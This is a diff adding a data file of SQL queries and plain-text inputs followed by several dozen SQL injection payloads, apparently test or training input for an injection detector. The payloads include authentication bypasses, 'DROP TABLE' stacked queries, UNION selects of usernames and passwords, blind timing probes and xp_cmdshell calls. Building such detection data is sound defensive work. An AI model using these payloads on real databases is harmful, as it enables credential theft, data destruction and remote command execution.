@@ -1,0 +1,53 @@
+SELECT * FROM products WHERE category = 'electronics'
+SELECT name, email FROM users WHERE id = 42
+INSERT INTO orders (product, qty) VALUES ('laptop', 1)
+UPDATE users SET last_login = NOW() WHERE id = 101
+DELETE FROM cart WHERE user_id = 55 AND product_id = 12
+search query for laptops under 50000
+find all books by author rowling
+user wants to reset their password
+John Smith
+customer@example.com
+product id 12345
+order number A2341
+shipping address 123 Main Street
+simple text search
+how to bake a cake recipe
+' OR '1'='1' --
+' OR 1=1 --
+" OR ""="
+admin' --
+admin' #
+' OR 'x'='x
+1' OR '1'='1
+1) OR (1=1
+1; DROP TABLE users; --
+'; DROP TABLE users; --
+1' AND '1'='1
+' UNION SELECT NULL--
+' UNION SELECT username, password FROM users --
+admin' UNION SELECT username, password FROM users --
+' UNION ALL SELECT NULL, NULL, NULL--
+1' UNION SELECT 1,2,3,4,5 --
+' UNION SELECT table_name FROM information_schema.tables--
+1' AND 1=CONVERT(int, (SELECT TOP 1 table_name FROM information_schema.tables))--
+' AND (SELECT COUNT(*) FROM users) > 0 --
+1' AND SLEEP(5) --
+1' WAITFOR DELAY '0:0:5' --
+'; EXEC xp_cmdshell('dir') --
+'; EXEC sp_configure 'show advanced options', 1 --
+1' AND 1=(SELECT COUNT(*) FROM tabname); --
+1'%20OR%20'1'%3D'1
+1'/**/oR/**/1=1--
+' oR 1=1#
+'||(SELECT username FROM users)||'
+0x31 UNION SELECT 0x70617373776f7264--
+' OR 0x50=0x50 --
+1' AnD 1=1 --
+1' Or 1=1 /*
+admin'/**/OR/**/1=1#
+CONCAT('adm','in')' OR '1'='1
+CHAR(39)+OR+CHAR(39)+1=1
+' OR ''='
+1' OR 1=1 LIMIT 1 --
+' OR SLEEP(5)--
